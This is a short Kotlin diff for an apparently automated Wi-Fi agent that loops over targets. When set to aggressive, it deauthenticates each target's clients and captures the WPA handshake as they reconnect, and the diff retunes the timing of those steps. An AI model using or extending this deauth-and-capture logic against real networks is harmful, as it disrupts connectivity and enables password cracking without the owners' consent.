@@ -63,15 +63,12 @@ class Agent(
                 continue
             }
 
+            // Start monitoring, deauth once, then listen long enough for the
+            // client to reconnect (that reconnect is the 4-way handshake).
             marauder.monitor()
-
-            if (aggressive) {
-                // Deauth the target to knock clients off; the sniffer above
-                // catches the EAPOL frames when they reconnect.
-                marauder.deauth(target)
-                delay(DEAUTH_MS)
-            }
-            delay(SNIFF_MS)
+            delay(1_000)
+            if (aggressive) marauder.deauth(target)
+            delay(CAPTURE_MS)
             marauder.stop()
 
             visited += target.bssid
@@ -90,9 +87,8 @@ class Agent(
     }
 
     companion object {
-        private const val SCAN_MS = 6_000L
-        private const val SNIFF_MS = 8_000L
-        private const val DEAUTH_MS = 2_000L
+        private const val SCAN_MS = 5_000L
+        private const val CAPTURE_MS = 12_000L   // listen window for the reconnect handshake
         private const val IDLE_MS = 4_000L
     }
 }
